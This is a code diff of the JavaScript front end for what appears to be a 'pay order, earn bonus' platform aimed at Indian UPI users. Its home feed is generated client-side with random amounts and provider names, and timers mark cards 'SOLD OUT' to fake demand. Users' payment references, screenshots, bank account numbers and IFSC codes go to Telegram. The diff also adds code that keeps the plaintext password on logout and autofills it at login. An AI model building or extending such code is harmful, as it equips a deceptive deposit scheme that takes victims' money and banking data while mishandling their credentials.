+    payScreenshotPreview.src = ""; payScreenshotPreview.classList.remove("is-visible");
     document.getElementById("payStatusText").classList.remove("is-ok");
     document.getElementById("payStatusText").textContent = "";
     document.getElementById("paymentModal").hidden = false;
@@ -767,12 +574,7 @@ document.addEventListener("DOMContentLoaded", () => {
     renderTimer();
     payCountdownInterval = setInterval(() => {
       secsLeft -= 1;
-      if (secsLeft <= 0) {
-        clearInterval(payCountdownInterval);
-        document.getElementById("payTimerText").textContent = "00:00";
-        document.getElementById("payStatusText").textContent = "Session expired. Please go back and try again.";
-        return;
-      }
+      if (secsLeft <= 0) { clearInterval(payCountdownInterval); document.getElementById("payTimerText").textContent = "00:00"; document.getElementById("payStatusText").textContent = "Session expired. Please go back and try again."; return; }
       renderTimer();
     }, 1000);
   }
@@ -781,9 +583,7 @@ document.addEventListener("DOMContentLoaded", () => {
     if (payCountdownInterval) clearInterval(payCountdownInterval);
     document.getElementById("paymentModal").hidden = true;
     activePaymentOrder = null;
-    if (activeUserMobile && document.getElementById("tabOrders").classList.contains("is-active")) {
-      renderOrderHistory();
-    }
+    if (activeUserMobile && document.getElementById("tabOrders").classList.contains("is-active")) renderOrderHistory();
   }
 
   document.getElementById("payCloseBtn").addEventListener("click", closePaymentModal);
@@ -800,73 +600,40 @@ document.addEventListener("DOMContentLoaded", () => {
     const submitBtn = document.getElementById("paySubmitBtn");
     status.classList.remove("is-ok");
     if (!activePaymentOrder) return;
-
     const utr = document.getElementById("payUtrInput").value.trim().replace(/\D/g, "");
     if (utr.length < 8) { status.textContent = "Please enter a valid UTR / UPI Ref No (at least 8 digits)."; return; }
     const screenshotFile = payScreenshotInput.files && payScreenshotInput.files[0];
     if (!screenshotFile) { status.textContent = "Please upload your payment screenshot."; return; }
-
-    const selectedMethod = "UPI";
     const amtNum = Number(activePaymentOrder.amount);
     const bonusNum = Number(activePaymentOrder.bonus);
     const reqId = activePaymentOrder.reqId || genId("DP");
     const taskId = activePaymentOrder.taskId || genId("SP");
     const orderCode = activePaymentOrder.orderCode || taskId;
-    const user = getActiveUser();
-    const username = user?.username || "User";
-
-    submitBtn.disabled = true;
-    submitBtn.textContent = "Submitting...";
-    status.textContent = "Uploading screenshot to verification desk...";
-
-    await sendDepositToTelegram(reqId, activeUserMobile, username, amtNum, utr, selectedMethod, screenshotFile, orderCode);
-
+    const username = getActiveUser()?.username || "User";
+    submitBtn.disabled = true; submitBtn.textContent = "Submitting..."; status.textContent = "Uploading screenshot to verification desk...";
+    await sendDepositToTelegram(reqId, activeUserMobile, username, amtNum, utr, "UPI", screenshotFile, orderCode);
     updateActiveUser((u) => {
       u.history = u.history || { success: [], pending: [], failed: [] };
       const existingIdx = u.history.pending.findIndex((p) => p.reqId === reqId);
-      const record = {
-        reqId, taskId, orderCode,
-        amount: amtNum.toLocaleString("en-IN", { minimumFractionDigits: 2 }),
-        amountNum: amtNum,
-        bonus: bonusNum.toLocaleString("en-IN", { minimumFractionDigits: 2 }),
-        bonusNum,
-        source: activePaymentOrder.source,
-        method: selectedMethod,
-        utr,
-        utrSubmitted: true,
-        time: new Date().toLocaleString("en-IN", { dateStyle: "medium", timeStyle: "short" }) + " IST",
-        status: "submitted",
-      };
-      if (existingIdx !== -1) u.history.pending[existingIdx] = record;
-      else u.history.pending.unshift(record);
+      const record = { reqId, taskId, orderCode, amount: amtNum.toLocaleString("en-IN", { minimumFractionDigits: 2 }), amountNum: amtNum, bonus: bonusNum.toLocaleString("en-IN", { minimumFractionDigits: 2 }), bonusNum, source: activePaymentOrder.source, method: "UPI", utr, utrSubmitted: true, time: new Date().toLocaleString("en-IN", { dateStyle: "medium", timeStyle: "short" }) + " IST", status: "submitted" };
+      if (existingIdx !== -1) u.history.pending[existingIdx] = record; else u.history.pending.unshift(record);
     });
-
-    submitBtn.disabled = false;
-    submitBtn.textContent = "Submit UTR / Ref No";
-    syncWalletUI();
-    closePaymentModal();
-    activeOrderStatus = "pending";
-    syncSegmentButtons();
-    renderOrderHistory();
-    switchTab("tabOrders");
+    submitBtn.disabled = false; submitBtn.textContent = "Submit UTR / Ref No";
+    syncWalletUI(); closePaymentModal();
+    activeOrderStatus = "pending"; syncSegmentButtons(); renderOrderHistory(); switchTab("tabOrders");
   });
 
-  function pickTierAmount(tier = activePriceTier) {
-    const pool = PRICE_TIERS[tier] || PRICE_TIERS.all;
-    return pool[Math.floor(Math.random() * pool.length)];
-  }
+  function pickTierAmount(tier = activePriceTier) { const pool = PRICE_TIERS[tier] || PRICE_TIERS.all; return pool[Math.floor(Math.random() * pool.length)]; }
   function makeOrder(slotKey, intervalSec, entering = false, tier = activePriceTier) {
     const amount = pickTierAmount(tier);
     const bonus = Math.max(25, Math.round(amount * 0.25));
     const source = providers[Math.floor(Math.random() * providers.length)];
-    const orderCode = genId("SP");
-    return { slotKey, intervalSec, amount, bonus, source, orderCode, state: "active", busy: false, entering };
+    return { slotKey, intervalSec, amount, bonus, source, orderCode: genId("SP"), state: "active", busy: false, entering };
   }
 
   function createOrderCardElement(slotKey, idx) {
     const card = document.createElement("article");
-    card.className = "order-card";
-    card.dataset.slotKey = String(slotKey);
+    card.className = "order-card"; card.dataset.slotKey = String(slotKey);
     card.style.setProperty("--wiggle-delay", `${((idx % 6) * 0.45).toFixed(2)}s`);
     card.innerHTML = `<div><div class="order-amount"></div><span class="bonus-pill"></span><div class="order-source"><span>Payout Requests From</span><span class="source-tag"></span></div></div><button type="button" class="pay-btn"></button>`;
     card.querySelector(".pay-btn").addEventListener("click", () => {
@@ -884,17 +651,13 @@ document.addEventListener("DOMContentLoaded", () => {
     card.querySelector(".bonus-pill").innerHTML = `${iconMarkup("ic-gift", "ico-sm")} +₹${order.bonus.toLocaleString("en-IN")} bonus`;
     card.querySelector(".source-tag").textContent = order.source;
     const btn = card.querySelector(".pay-btn");
-    btn.disabled = isSold || isExiting;
-    btn.classList.toggle("is-sold", isSold || isExiting);
+    btn.disabled = isSold || isExiting; btn.classList.toggle("is-sold", isSold || isExiting);
     btn.innerHTML = isSold ? `${iconMarkup("ic-ban", "ico-sm")} SOLD OUT` : `${iconMarkup("ic-card", "ico-sm")} PAY ORDER`;
     card.classList.remove("is-wiggle", "is-slide-in", "is-slide-out", "is-sold-line");
     if (isExiting) card.classList.add("is-slide-out");
     else if (isSold) card.classList.add("is-sold-line");
-    else if (order.entering) {
-      void card.offsetWidth;
-      card.classList.add("is-slide-in");
-      order.entering = false;
-    } else card.classList.add("is-wiggle");
+    else if (order.entering) { void card.offsetWidth; card.classList.add("is-slide-in"); order.entering = false; }
+    else card.classList.add("is-wiggle");
   }
 
   function renderOrders(reorder = false) {
@@ -906,28 +669,15 @@ document.addEventListener("DOMContentLoaded", () => {
     ordersFeed.forEach((order, idx) => {
       const key = String(order.slotKey);
       let card = existingMap.get(key);
-      if (!card) {
-        card = createOrderCardElement(order.slotKey, idx);
-        listEl.appendChild(card);
-      } else if (reorder) listEl.appendChild(card);
+      if (!card) { card = createOrderCardElement(order.slotKey, idx); listEl.appendChild(card); }
+      else if (reorder) listEl.appendChild(card);
       syncCardVisual(card, order, idx);
     });
   }
 
-  function updateSingleCard(order) {
-    const card = document.getElementById("ordersList").querySelector(`.order-card[data-slot-key="${order.slotKey}"]`);
-    const idx = ordersFeed.findIndex((o) => o.slotKey === order.slotKey);
-    if (card && idx !== -1) syncCardVisual(card, order, idx);
-  }
-  function clearSlotTimer(slotKey) {
-    const t = slotTimers.get(slotKey);
-    if (t) { clearTimeout(t); slotTimers.delete(slotKey); }
-  }
-  function stopFeedTimers() {
-    slotTimers.forEach((id) => clearTimeout(id));
-    slotTimers.clear();
-    ordersFeed.forEach((o) => { o.busy = false; o.state = "active"; o.entering = false; });
-  }
+  function updateSingleCard(order) { const card = document.getElementById("ordersList").querySelector(`.order-card[data-slot-key="${order.slotKey}"]`); const idx = ordersFeed.findIndex((o) => o.slotKey === order.slotKey); if (card && idx !== -1) syncCardVisual(card, order, idx); }
+  function clearSlotTimer(slotKey) { const t = slotTimers.get(slotKey); if (t) { clearTimeout(t); slotTimers.delete(slotKey); } }
+  function stopFeedTimers() { slotTimers.forEach((id) => clearTimeout(id)); slotTimers.clear(); ordersFeed.forEach((o) => { o.busy = false; o.state = "active"; o.entering = false; }); }
 
   function scheduleSlotCycle(slotKey, intervalSec) {
     const scheduleNext = (delayMs) => { clearSlotTimer(slotKey); slotTimers.set(slotKey, setTimeout(run, delayMs)); };
@@ -935,23 +685,12 @@ document.addEventListener("DOMContentLoaded", () => {
       const slotIndex = ordersFeed.findIndex((o) => o.slotKey === slotKey);
       if (slotIndex === -1) return;
       const current = ordersFeed[slotIndex];
-      if (!dashboardView.classList.contains("is-active") || !document.getElementById("tabHome").classList.contains("is-active")) {
-        scheduleNext(intervalSec * 1000);
-        return;
-      }
+      if (!dashboardView.classList.contains("is-active") || !document.getElementById("tabHome").classList.contains("is-active")) { scheduleNext(intervalSec * 1000); return; }
       if (current.busy) { scheduleNext(1000); return; }
-      current.busy = true;
-      current.state = "sold";
-      updateSingleCard(current);
+      current.busy = true; current.state = "sold"; updateSingleCard(current);
       const t1 = setTimeout(() => {
-        current.state = "exiting";
-        updateSingleCard(current);
-        const t2 = setTimeout(() => {
-          const newOrder = makeOrder(slotKey, intervalSec, true, activePriceTier);
-          const idxNow = ordersFeed.findIndex((o) => o.slotKey === slotKey);
-          if (idxNow !== -1) { ordersFeed[idxNow] = newOrder; updateSingleCard(newOrder); }
-          scheduleNext(intervalSec * 1000);
-        }, 620);
+        current.state = "exiting"; updateSingleCard(current);
+        const t2 = setTimeout(() => { const newOrder = makeOrder(slotKey, intervalSec, true, activePriceTier); const idxNow = ordersFeed.findIndex((o) => o.slotKey === slotKey); if (idxNow !== -1) { ordersFeed[idxNow] = newOrder; updateSingleCard(newOrder); } scheduleNext(intervalSec * 1000); }, 620);
         slotTimers.set(slotKey, t2);
       }, 850);
       slotTimers.set(slotKey, t1);
@@ -994,6 +733,7 @@ document.addEventListener("DOMContentLoaded", () => {
     authView.classList.add("is-active");
     dashboardView.classList.remove("is-active");
     Object.entries(authPages).forEach(([id, el]) => el.classList.toggle("is-active", id === pageId));
+    if (pageId === "loginPage") fillLoginFromSavedCreds();
   }
 
   function openDashboard(mobile) {
@@ -1004,76 +744,39 @@ document.addEventListener("DOMContentLoaded", () => {
       showAuthPage("loginPage");
       return;
     }
-    activeUserMobile = mobile;
-    setSession(mobile);
-    phoneRevealed = false;
+    activeUserMobile = mobile; setSession(mobile); phoneRevealed = false;
     document.getElementById("profileUsername").textContent = user.username;
     document.getElementById("profilePhoneText").textContent = "······" + mobile.slice(-4);
-    syncWalletUI();
-    authView.classList.remove("is-active");
-    dashboardView.classList.add("is-active");
+    syncWalletUI(); authView.classList.remove("is-active"); dashboardView.classList.add("is-active");
     setWithdrawMethod("bank");
     if (supportMsgs) supportMsgs.innerHTML = "";
-    renderOrderHistory();
-    renderWithdrawalHistory();
-    switchTab("tabHome");
-    setPriceTier(activePriceTier);
+    renderOrderHistory(); renderWithdrawalHistory(); switchTab("tabHome"); setPriceTier(activePriceTier);
     pushUiHistory(true);
   }
 
   function renderWithdrawalTab(container) {
-    const user = getActiveUser();
-    const requests = user?.withdrawals || [];
-    const titleEl = document.getElementById("ordersSectionTitle");
-    titleEl.textContent = requests.length ? `WITHDRAW REQUESTS (${requests.length})` : "WITHDRAW REQUESTS";
-    if (!requests.length) {
-      container.innerHTML = `<div class="empty-card"><div class="empty-icon">${iconMarkup("ic-inbox", "ico-lg")}</div><h3>No withdrawal requests yet</h3><p>Submit a withdrawal request from Profile → Request Withdrawal.</p></div>`;
-      return;
-    }
+    const requests = getActiveUser()?.withdrawals || [];
+    document.getElementById("ordersSectionTitle").textContent = requests.length ? `WITHDRAW REQUESTS (${requests.length})` : "WITHDRAW REQUESTS";
+    if (!requests.length) { container.innerHTML = `<div class="empty-card"><div class="empty-icon">${iconMarkup("ic-inbox", "ico-lg")}</div><h3>No withdrawal requests yet</h3><p>Submit a withdrawal request from Profile → Request Withdrawal.</p></div>`; return; }
     container.innerHTML = `<div class="orders-list">${requests.map((r) => {
       const st = r.status || "pending";
       const cls = st === "success" ? "is-approved" : st === "failed" ? "is-rejected" : "";
       const txt = st === "success" ? `${iconMarkup("ic-check", "ico-sm")} SUCCESS` : st === "failed" ? `${iconMarkup("ic-x", "ico-sm")} FAILED` : `${iconMarkup("ic-clock", "ico-sm")} PENDING`;
-      return `<article class="history-card">
-        <div class="history-top"><div class="history-amount">₹${escapeHtml(r.amount)}</div><span class="status-pill ${cls}">${txt}</span></div>
-        <div class="history-meta">${escapeHtml(r.method)} • ${escapeHtml(r.detail)}</div>
-        <div class="history-meta">${iconMarkup("ic-clock", "ico-sm")} ${escapeHtml(r.time)}</div>
-        ${r.reqId ? `<div class="task-row"><span>Request ID:</span><span class="task-id">${escapeHtml(r.reqId)}</span><button type="button" class="copy-btn" data-copy-id="${escapeHtml(r.reqId)}">${iconMarkup("ic-copy", "ico-sm")} Copy</button></div>` : ""}
-      </article>`;
+      return `<article class="history-card"><div class="history-top"><div class="history-amount">₹${escapeHtml(r.amount)}</div><span class="status-pill ${cls}">${txt}</span></div><div class="history-meta">${escapeHtml(r.method)} • ${escapeHtml(r.detail)}</div><div class="history-meta">${iconMarkup("ic-clock", "ico-sm")} ${escapeHtml(r.time)}</div>${r.reqId ? `<div class="task-row"><span>Request ID:</span><span class="task-id">${escapeHtml(r.reqId)}</span><button type="button" class="copy-btn" data-copy-id="${escapeHtml(r.reqId)}">${iconMarkup("ic-copy", "ico-sm")} Copy</button></div>` : ""}</article>`;
     }).join("")}</div>`;
-    container.querySelectorAll(".copy-btn").forEach((btn) => btn.addEventListener("click", async () => {
-      try { await navigator.clipboard.writeText(btn.dataset.copyId); } catch (_) {}
-      const prev = btn.innerHTML;
-      btn.innerHTML = `${iconMarkup("ic-check", "ico-sm")} Copied`;
-      setTimeout(() => (btn.innerHTML = prev), 1400);
-    }));
+    container.querySelectorAll(".copy-btn").forEach((btn) => btn.addEventListener("click", async () => { try { await navigator.clipboard.writeText(btn.dataset.copyId); } catch (_) {} const prev = btn.innerHTML; btn.innerHTML = `${iconMarkup("ic-check", "ico-sm")} Copied`; setTimeout(() => (btn.innerHTML = prev), 1400); }));
   }
 
   function renderOrderHistory() {
-    const user = getActiveUser();
-    const rawHistory = user?.history || { success: [], pending: [], failed: [] };
-    const historyData = {
-      success: (rawHistory.success || []).map((it) => normalizeHistoryRecord(it, "success")),
-      pending: rawHistory.pending || [],
-      failed: (rawHistory.failed || []).map((it) => normalizeHistoryRecord(it, "failed")),
-    };
-    const titleEl = document.getElementById("ordersSectionTitle");
-    const container = document.getElementById("ordersHistoryContainer");
-
+    const rawHistory = getActiveUser()?.history || { success: [], pending: [], failed: [] };
+    const historyData = { success: (rawHistory.success || []).map((it) => normalizeHistoryRecord(it, "success")), pending: rawHistory.pending || [], failed: (rawHistory.failed || []).map((it) => normalizeHistoryRecord(it, "failed")) };
+    const titleEl = document.getElementById("ordersSectionTitle"); const container = document.getElementById("ordersHistoryContainer");
     if (activeOrderStatus === "withdraw") { renderWithdrawalTab(container); return; }
-
     const items = historyData[activeOrderStatus] || [];
-    const tabMeta = {
-      success: { title: "SUCCESS ORDERS", emptyTitle: "No approved orders found", emptyDesc: "Your approved orders will appear here." },
-      pending: { title: "PENDING ORDERS", emptyTitle: "No pending orders found", emptyDesc: "Claimed orders awaiting verification appear here." },
-      failed: { title: "FAILED ORDERS", emptyTitle: "No rejected or cancelled orders found", emptyDesc: "Your rejected or cancelled orders will appear here." },
-    };
+    const tabMeta = { success: { title: "SUCCESS ORDERS", emptyTitle: "No approved orders found", emptyDesc: "Your approved orders will appear here." }, pending: { title: "PENDING ORDERS", emptyTitle: "No pending orders found", emptyDesc: "Claimed orders awaiting verification appear here." }, failed: { title: "FAILED ORDERS", emptyTitle: "No rejected or cancelled orders found", emptyDesc: "Your rejected or cancelled orders will appear here." } };
     const meta = tabMeta[activeOrderStatus] || tabMeta.pending;
     titleEl.textContent = items.length ? `${meta.title} (${items.length})` : meta.title;
-    if (!items.length) {
-      container.innerHTML = `<div class="empty-card"><div class="empty-icon">${iconMarkup("ic-inbox", "ico-lg")}</div><h3>${meta.emptyTitle}</h3><p>${meta.emptyDesc}</p></div>`;
-      return;
-    }
+    if (!items.length) { container.innerHTML = `<div class="empty-card"><div class="empty-icon">${iconMarkup("ic-inbox", "ico-lg")}</div><h3>${meta.emptyTitle}</h3><p>${meta.emptyDesc}</p></div>`; return; }
     const isPendingTab = activeOrderStatus === "pending";
     container.innerHTML = `<div class="orders-list">${items.map((item) => {
       const effectiveStatus = activeOrderStatus === "failed" ? "failed" : activeOrderStatus === "success" ? "success" : (item.status === "failed" || item.status === "success" ? item.status : "pending");
@@ -1083,68 +786,21 @@ document.addEventListener("DOMContentLoaded", () => {
       const isSubmitted = item.status === "submitted" || Boolean(item.utrSubmitted) || Boolean(item.utr);
       const showPendingActions = isPendingTab && effectiveStatus === "pending" && !isSubmitted;
       const code = item.orderCode || item.taskId || "";
-
-      return `
-      <article class="history-card">
-        <div class="history-top"><div class="history-amount">₹${escapeHtml(item.amount)}</div><span class="status-pill ${pillClass}">${pillText}</span></div>
-        <div><span class="bonus-pill" style="margin-bottom:0;">${iconMarkup("ic-gift", "ico-sm")} +₹${escapeHtml(item.bonus)} bonus</span></div>
-        <div class="order-source"><span>Payout Requests From</span><span class="source-tag">${escapeHtml(item.source)}</span></div>
-        ${item.utr ? `<div class="history-meta">UTR: <strong>${escapeHtml(item.utr)}</strong>${item.method ? ` • ${escapeHtml(item.method)}` : ""}</div>` : ""}
-        <div class="history-meta">${iconMarkup("ic-clock", "ico-sm")} ${escapeHtml(item.time)}</div>
-        <div class="task-row"><span>Order Code:</span><span class="task-id">${escapeHtml(code)}</span><button type="button" class="copy-btn" data-copy-id="${escapeHtml(code)}">${iconMarkup("ic-copy", "ico-sm")} Copy</button></div>
-        ${showPendingActions ? `
-        <div style="display:flex;gap:10px;margin-top:6px;">
-          <button type="button" class="pay-btn" style="flex:1;padding:10px;font-size:12px;" data-pay-again="${escapeHtml(item.reqId)}">${iconMarkup("ic-card", "ico-sm")} Pay Again</button>
-          <button type="button" class="pay-btn" style="flex:1;padding:10px;font-size:12px;background:#b91c1c;color:#fff;" data-cancel-order="${escapeHtml(item.reqId)}">${iconMarkup("ic-x", "ico-sm")} Cancel</button>
-        </div>
-        ` : ""}
-      </article>`;
+      return `<article class="history-card"><div class="history-top"><div class="history-amount">₹${escapeHtml(item.amount)}</div><span class="status-pill ${pillClass}">${pillText}</span></div><div><span class="bonus-pill" style="margin-bottom:0;">${iconMarkup("ic-gift", "ico-sm")} +₹${escapeHtml(item.bonus)} bonus</span></div><div class="order-source"><span>Payout Requests From</span><span class="source-tag">${escapeHtml(item.source)}</span></div>${item.utr ? `<div class="history-meta">UTR: <strong>${escapeHtml(item.utr)}</strong>${item.method ? ` • ${escapeHtml(item.method)}` : ""}</div>` : ""}<div class="history-meta">${iconMarkup("ic-clock", "ico-sm")} ${escapeHtml(item.time)}</div><div class="task-row"><span>Order Code:</span><span class="task-id">${escapeHtml(code)}</span><button type="button" class="copy-btn" data-copy-id="${escapeHtml(code)}">${iconMarkup("ic-copy", "ico-sm")} Copy</button></div>${showPendingActions ? `<div style="display:flex;gap:10px;margin-top:6px;"><button type="button" class="pay-btn" style="flex:1;padding:10px;font-size:12px;" data-pay-again="${escapeHtml(item.reqId)}">${iconMarkup("ic-card", "ico-sm")} Pay Again</button><button type="button" class="pay-btn" style="flex:1;padding:10px;font-size:12px;background:#b91c1c;color:#fff;" data-cancel-order="${escapeHtml(item.reqId)}">${iconMarkup("ic-x", "ico-sm")} Cancel</button></div>` : ""}</article>`;
     }).join("")}</div>`;
-
-    container.querySelectorAll(".copy-btn").forEach((btn) => btn.addEventListener("click", async () => {
-      try { await navigator.clipboard.writeText(btn.dataset.copyId); } catch (_) {}
-      const prev = btn.innerHTML;
-      btn.innerHTML = `${iconMarkup("ic-check", "ico-sm")} Copied`;
-      setTimeout(() => (btn.innerHTML = prev), 1400);
-    }));
-
+    container.querySelectorAll(".copy-btn").forEach((btn) => btn.addEventListener("click", async () => { try { await navigator.clipboard.writeText(btn.dataset.copyId); } catch (_) {} const prev = btn.innerHTML; btn.innerHTML = `${iconMarkup("ic-check", "ico-sm")} Copied`; setTimeout(() => (btn.innerHTML = prev), 1400); }));
     if (isPendingTab) {
-      container.querySelectorAll("[data-pay-again]").forEach((btn) => btn.addEventListener("click", () => {
-        const item = (historyData.pending || []).find((p) => p.reqId === btn.dataset.payAgain);
-        if (item && item.status === "pending" && !item.utrSubmitted && !item.utr) {
-          openPaymentModal({ reqId: item.reqId, taskId: item.taskId, orderCode: item.orderCode || item.taskId, amount: item.amountNum || parseMoneyNum(item.amount), bonus: item.bonusNum || parseMoneyNum(item.bonus), source: item.source });
-        }
-      }));
-      container.querySelectorAll("[data-cancel-order]").forEach((btn) => btn.addEventListener("click", () => {
-        const reqId = btn.dataset.cancelOrder;
-        updateActiveUser((u) => {
-          u.history = u.history || { success: [], pending: [], failed: [] };
-          const idx = u.history.pending.findIndex((p) => p.reqId === reqId && p.status === "pending" && !p.utrSubmitted && !p.utr);
-          if (idx !== -1) {
-            const [removed] = u.history.pending.splice(idx, 1);
-            removed.resolvedAt = new Date().toLocaleString("en-IN");
-            removed.status = "failed";
-            removed.utrSubmitted = false;
-            u.history.failed.unshift(removed);
-          }
-        });
-        syncWalletUI();
-        renderOrderHistory();
-      }));
+      container.querySelectorAll("[data-pay-again]").forEach((btn) => btn.addEventListener("click", () => { const item = (historyData.pending || []).find((p) => p.reqId === btn.dataset.payAgain); if (item && item.status === "pending" && !item.utrSubmitted && !item.utr) openPaymentModal({ reqId: item.reqId, taskId: item.taskId, orderCode: item.orderCode || item.taskId, amount: item.amountNum || parseMoneyNum(item.amount), bonus: item.bonusNum || parseMoneyNum(item.bonus), source: item.source }); }));
+      container.querySelectorAll("[data-cancel-order]").forEach((btn) => btn.addEventListener("click", () => { const reqId = btn.dataset.cancelOrder; updateActiveUser((u) => { u.history = u.history || { success: [], pending: [], failed: [] }; const idx = u.history.pending.findIndex((p) => p.reqId === reqId && p.status === "pending" && !p.utrSubmitted && !p.utr); if (idx !== -1) { const [removed] = u.history.pending.splice(idx, 1); removed.resolvedAt = new Date().toLocaleString("en-IN"); removed.status = "failed"; removed.utrSubmitted = false; u.history.failed.unshift(removed); } }); syncWalletUI(); renderOrderHistory(); }));
     }
   }
 
-  function syncSegmentButtons() {
-    document.querySelectorAll(".seg-btn").forEach((btn) => btn.classList.toggle("is-active", btn.dataset.orderStatus === activeOrderStatus));
-  }
+  function syncSegmentButtons() { document.querySelectorAll(".seg-btn").forEach((btn) => btn.classList.toggle("is-active", btn.dataset.orderStatus === activeOrderStatus)); }
 
   function switchTab(tabId) {
     activeTabId = tabId;
     const isProfileRelated = tabId === "tabProfile" || PROFILE_SUBPAGES.includes(tabId);
-    document.querySelectorAll(".nav-btn").forEach((b) => {
-      const target = b.dataset.tab;
-      b.classList.toggle("is-active", target === tabId || (target === "tabProfile" && isProfileRelated));
-    });
+    document.querySelectorAll(".nav-btn").forEach((b) => { const target = b.dataset.tab; b.classList.toggle("is-active", target === tabId || (target === "tabProfile" && isProfileRelated)); });
     document.querySelectorAll(".dash-tab").forEach((tab) => tab.classList.toggle("is-active", tab.id === tabId));
     if (tabId === "tabHome") renderOrders(false);
     if (tabId === "tabOrders") renderOrderHistory();
@@ -1155,19 +811,10 @@ document.addEventListener("DOMContentLoaded", () => {
   }
 
   function renderWithdrawalHistory() {
-    const user = getActiveUser();
-    const requests = user?.withdrawals || [];
+    const requests = getActiveUser()?.withdrawals || [];
     const box = document.getElementById("withdrawalHistoryList");
-    if (!requests.length) {
-      box.innerHTML = `<div class="empty-card"><div class="empty-icon">${iconMarkup("ic-inbox", "ico-lg")}</div><h3>No withdrawal requests yet</h3><p>Your withdrawal history will appear here.</p></div>`;
-      return;
-    }
-    box.innerHTML = `<div class="orders-list">${requests.map((r) => {
-      const st = r.status || "pending";
-      const cls = st === "success" ? "is-approved" : st === "failed" ? "is-rejected" : "";
-      const txt = st === "success" ? `${iconMarkup("ic-check", "ico-sm")} SUCCESS` : st === "failed" ? `${iconMarkup("ic-x", "ico-sm")} FAILED` : `${iconMarkup("ic-clock", "ico-sm")} PENDING`;
-      return `<article class="history-card"><div class="history-top"><div class="history-amount">₹${escapeHtml(r.amount)}</div><span class="status-pill ${cls}">${txt}</span></div><div class="history-meta">${escapeHtml(r.method)} • ${escapeHtml(r.detail)} • ${escapeHtml(r.time)}</div></article>`;
-    }).join("")}</div>`;
+    if (!requests.length) { box.innerHTML = `<div class="empty-card"><div class="empty-icon">${iconMarkup("ic-inbox", "ico-lg")}</div><h3>No withdrawal requests yet</h3><p>Your withdrawal history will appear here.</p></div>`; return; }
+    box.innerHTML = `<div class="orders-list">${requests.map((r) => { const st = r.status || "pending"; const cls = st === "success" ? "is-approved" : st === "failed" ? "is-rejected" : ""; const txt = st === "success" ? `${iconMarkup("ic-check", "ico-sm")} SUCCESS` : st === "failed" ? `${iconMarkup("ic-x", "ico-sm")} FAILED` : `${iconMarkup("ic-clock", "ico-sm")} PENDING`; return `<article class="history-card"><div class="history-top"><div class="history-amount">₹${escapeHtml(r.amount)}</div><span class="status-pill ${cls}">${txt}</span></div><div class="history-meta">${escapeHtml(r.method)} • ${escapeHtml(r.detail)} • ${escapeHtml(r.time)}</div></article>`; }).join("")}</div>`;
   }
 
   document.querySelectorAll(".nav-btn").forEach((btn) => btn.addEventListener("click", () => switchTab(btn.dataset.tab)));
@@ -1175,99 +822,60 @@ document.addEventListener("DOMContentLoaded", () => {
   document.querySelectorAll("[data-back-profile]").forEach((btn) => btn.addEventListener("click", () => switchTab("tabProfile")));
 
   document.getElementById("logoutBtn").addEventListener("click", () => {
-    activeUserMobile = null;
-    setSession(null);
+    const lastMobile = activeUserMobile;
+    const lastPass = getActiveUser()?.password || "";
+    if (lastMobile) saveCredentials(lastMobile, lastPass);
+    activeUserMobile = null; setSession(null);
     if (supportMsgs) supportMsgs.innerHTML = "";
-    document.getElementById("loginForm").reset();
     document.getElementById("loginStatus").textContent = "";
     showAuthPage("loginPage");
   });
 
-  document.getElementById("togglePhoneBtn").addEventListener("click", () => {
-    if (!activeUserMobile) return;
-    phoneRevealed = !phoneRevealed;
-    document.getElementById("profilePhoneText").textContent = phoneRevealed ? `+91 ${activeUserMobile}` : "······" + activeUserMobile.slice(-4);
-  });
-
+  document.getElementById("togglePhoneBtn").addEventListener("click", () => { if (!activeUserMobile) return; phoneRevealed = !phoneRevealed; document.getElementById("profilePhoneText").textContent = phoneRevealed ? `+91 ${activeUserMobile}` : "······" + activeUserMobile.slice(-4); });
   document.querySelectorAll(".method-btn").forEach((btn) => btn.addEventListener("click", () => setWithdrawMethod(btn.dataset.method)));
 
   document.getElementById("bankWithdrawForm").addEventListener("submit", async (e) => {
     e.preventDefault();
-    const status = document.getElementById("withdrawStatus");
-    const user = getActiveUser();
-    const amt = Number(document.getElementById("bankAmount").value);
-    const holder = document.getElementById("bankHolder").value.trim();
-    const bankName = document.getElementById("bankName").value.trim();
-    const acc = document.getElementById("bankAccount").value.trim();
-    const ifsc = document.getElementById("bankIfsc").value.trim();
+    const status = document.getElementById("withdrawStatus"); const user = getActiveUser();
+    const amt = Number(document.getElementById("bankAmount").value); const holder = document.getElementById("bankHolder").value.trim(); const bankName = document.getElementById("bankName").value.trim(); const acc = document.getElementById("bankAccount").value.trim(); const ifsc = document.getElementById("bankIfsc").value.trim();
     status.classList.remove("is-ok");
     if (!user) return;
     if (!isValidWithdrawAmount(amt)) return (status.textContent = `Withdrawal amount must be in multiples of ${WITHDRAW_MULTIPLE} (e.g., 100, 200, 300).`);
     if (amt > Number(user.balance || 0)) return (status.textContent = "Insufficient balance. Please earn some balance before requesting a withdrawal.");
     if (!acc || !ifsc) return (status.textContent = "Please enter bank account number and IFSC code.");
-
-    const detail = `${bankName || "Bank"} • A/C ${acc} • IFSC ${ifsc}${holder ? ` • ${holder}` : ""}`;
-    const reqId = genId("WD");
-    updateActiveUser((u) => {
-      u.payoutDetails = u.payoutDetails || {};
-      u.payoutDetails.bank = { holder, bankName, account: acc, ifsc };
-      u.balance = Number((Number(u.balance) - amt).toFixed(2));
-      u.withdrawals.unshift({ reqId, amount: amt.toFixed(2), method: "BANK", detail, time: new Date().toLocaleString("en-IN", { dateStyle: "medium", timeStyle: "short" }) + " IST", status: "pending" });
-    });
-    syncWalletUI();
-    status.classList.add("is-ok");
-    status.textContent = "Request sent for approval...";
-    document.getElementById("bankAmount").value = "";
+    const detail = `${bankName || "Bank"} • A/C ${acc} • IFSC ${ifsc}${holder ? ` • ${holder}` : ""}`; const reqId = genId("WD");
+    updateActiveUser((u) => { u.payoutDetails = u.payoutDetails || {}; u.payoutDetails.bank = { holder, bankName, account: acc, ifsc }; u.balance = Number((Number(u.balance) - amt).toFixed(2)); u.withdrawals.unshift({ reqId, amount: amt.toFixed(2), method: "BANK", detail, time: new Date().toLocaleString("en-IN", { dateStyle: "medium", timeStyle: "short" }) + " IST", status: "pending" }); });
+    syncWalletUI(); status.classList.add("is-ok"); status.textContent = "Request sent for approval..."; document.getElementById("bankAmount").value = "";
     await sendWithdrawalToTelegram(reqId, activeUserMobile, user.username, detail, amt.toFixed(2), "BANK");
   });
 
   document.getElementById("upiWithdrawForm").addEventListener("submit", async (e) => {
     e.preventDefault();
-    const status = document.getElementById("upiStatus");
-    const user = getActiveUser();
-    const amt = Number(document.getElementById("upiAmount").value);
-    const upiId = document.getElementById("upiId").value.trim();
